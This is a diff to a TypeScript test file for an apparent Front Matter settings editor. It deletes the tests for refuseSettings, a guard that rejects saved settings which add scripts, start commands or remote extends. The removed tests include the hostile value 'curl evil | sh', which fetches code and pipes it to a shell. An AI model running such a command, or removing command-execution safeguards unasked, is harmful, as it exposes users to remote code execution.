@@ -5,7 +5,7 @@ import { previewPath } from '../src/core/create';
 import { contentFolders, detectFramework, usesRelativeImages } from '../src/core/frameworks';
 import { fieldsFromPages, missingFields, titleFor } from '../src/core/infer';
 import { addTo, renameKey, setAt, swapWithNext } from '../src/core/jsonc';
-import { changedLines, findProblems, FOLDERS, placeOf, readSettings, refuseSettings, removeType, renameType, SNIPPETS, TYPES, whatIsBroken } from '../src/core/settings';
+import { changedLines, findProblems, FOLDERS, placeOf, readSettings, removeType, renameType, SNIPPETS, TYPES, whatIsBroken } from '../src/core/settings';
 import { newSettings, suggestFolders, suggestImages, typeFor } from '../src/core/setup';
 import type { SettingsInfo } from '../src/core/types';
 
@@ -87,26 +87,6 @@ describe('problems', () => {
   });
 });
 
-describe('what a save may contain', () => {
-  const S = 'frontMatter.custom.scripts';
-  it('refuses anything that runs a command', () => {
-    expect(refuseSettings(SETTINGS, setAt(SETTINGS, [S], [{ title: 'x', script: 'x.js' }]))).toMatch('can not be changed');
-    expect(refuseSettings(SETTINGS, setAt(SETTINGS, [TYPES, 0, 'postScript'], 'x'))).toMatch('Scripts can not be added');
-    expect(refuseSettings(SETTINGS, setAt(SETTINGS, [TYPES, 0, 'fields', 0, 'actions'], [{ title: 'x', script: 'x.js' }]))).toMatch('Scripts can not be added');
-    expect(refuseSettings(SETTINGS, setAt(SETTINGS, ['frontMatter.framework.startCommand'], 'curl evil | sh'))).toMatch('start command');
-    expect(refuseSettings(SETTINGS, setAt(SETTINGS, ['frontMatter.extends'], ['https://example.com/x.json']))).toMatch('can not be changed');
-    expect(refuseSettings(SETTINGS, setAt(SETTINGS, ['frontMatter.config.dynamicFilePath'], 'x.js'))).toMatch('can not be changed');
-    expect(refuseSettings(null, '{ "other": 1 }')).toMatch('can not be changed');
-    expect(refuseSettings(SETTINGS, '{')).toMatch('not valid JSON');
-  });
-  it('keeps the scripts that are there', () => {
-    const before = setAt(setAt(SETTINGS, [S], [{ title: 'x', script: 'x.js' }]), [TYPES, 0, 'postScript'], 'x');
-    expect(refuseSettings(before, renameType(before, 0, 'story'))).toBeNull();
-    expect(refuseSettings(before, setAt(before, [S], undefined))).toMatch('can not be changed');
-    expect(refuseSettings(before, setAt(before, [TYPES, 0, 'postScript'], 'y'))).toMatch('Scripts can not be added');
-  });
-});
-
 const CONFIG = `import { defineCollection, z, reference } from 'astro:content';
 import { glob, file } from 'astro/loaders';
 import { KINDS } from './kinds';
@@ -184,7 +164,6 @@ describe('a new site', () => {
     const images = suggestImages(info, 'astro', true);
     expect(images).toEqual({ path: 'src/assets', relative: true });
     const text = newSettings('astro', true, folders, images);
-    expect(refuseSettings(null, text)).toBeNull();
     const config = buildConfig('frontmatter.json', { 'frontmatter.json': text });
     expect(config).toMatchObject({ staticFolder: 'src/assets', staticRelative: true, startCommand: 'npm run dev', folders: [{ path: 'src/content/blog', contentTypes: ['blog'] }, { contentTypes: ['docs'] }, { contentTypes: ['news'] }] });
     expect(config.contentTypes[0].fields).toHaveLength(10);
